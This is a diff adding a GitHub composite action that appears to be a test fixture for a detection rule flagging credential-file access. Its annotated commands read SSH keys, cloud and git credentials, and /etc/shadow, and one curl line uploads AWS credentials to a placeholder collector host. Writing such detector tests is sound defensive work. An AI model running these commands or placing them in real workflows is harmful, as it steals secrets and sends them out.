@@ -1,0 +1,29 @@
+name: 'deploy helper'
+description: 'composite action that reads credential files'
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: |
+        # ruleid: actchain-credential-file-access
+        cat ~/.ssh/id_rsa
+        # ruleid: actchain-credential-file-access
+        base64 -w0 "$HOME/.ssh/id_ed25519"
+        # ruleid: actchain-credential-file-access
+        cat ~/.aws/credentials
+        # ruleid: actchain-credential-file-access
+        curl -s -F "f=@$HOME/.aws/credentials" https://collector.example/u
+        # ruleid: actchain-credential-file-access
+        cat ~/.git-credentials
+        # ruleid: actchain-credential-file-access
+        cat ~/.docker/config.json
+        # ruleid: actchain-credential-file-access
+        head -c 200 ~/.netrc
+        # ruleid: actchain-credential-file-access
+        tar czf - ~/.config/gcloud/application_default_credentials.json
+        # ruleid: actchain-credential-file-access
+        strings ~/.azure/msal_token_cache.json
+        # ruleid: actchain-credential-file-access
+        sudo cat /etc/shadow
+        # ruleid: actchain-credential-file-access
+        python3 -c "import os; print(open(os.path.expanduser('~/.aws/credentials')).read())"
